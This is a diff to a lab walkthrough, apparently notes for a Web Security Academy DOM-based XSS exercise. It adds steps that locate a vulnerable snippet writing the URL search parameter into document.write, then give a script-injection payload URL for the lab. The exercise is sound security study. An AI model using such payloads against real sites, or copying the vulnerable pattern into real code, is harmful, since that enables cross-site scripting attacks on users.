@@ -60,7 +60,21 @@ viewed.***
 
 - Solution
 
-    1. Open Firefox's *Debugger* `⌘ ⌥ Z` and use search [`⌘ ⇧ F`](https://firefox-source-docs.mozilla.org/devtools-user/keyboard_shortcuts/index.html#debugger).
-    2. 
+    1. Do a random search query.
+    2. Open Firefox's *Debugger* `⌘ ⌥ Z` and use search [`⌘ ⇧ F`](https://firefox-source-docs.mozilla.org/devtools-user/keyboard_shortcuts/index.html#debugger).
+    3. Search for `location.search`. Observe the vulnerable code snippet.
+        ```js
+        function trackSearch(query) {
+        document.write('<img src="/resources/images/tracker.gif?searchTerms='+query+'">');
+        }
+        var query = (new URLSearchParams(window.location.search)).get('search');
+        if(query) {
+            trackSearch(query);
+        }
+        ```
+    4. Craft the XSS payload based on the code above.
+        ```
+        https://uuid.web-security-academy.net/?search="><script>alert(1)</script>
+        ```
 
 </details>
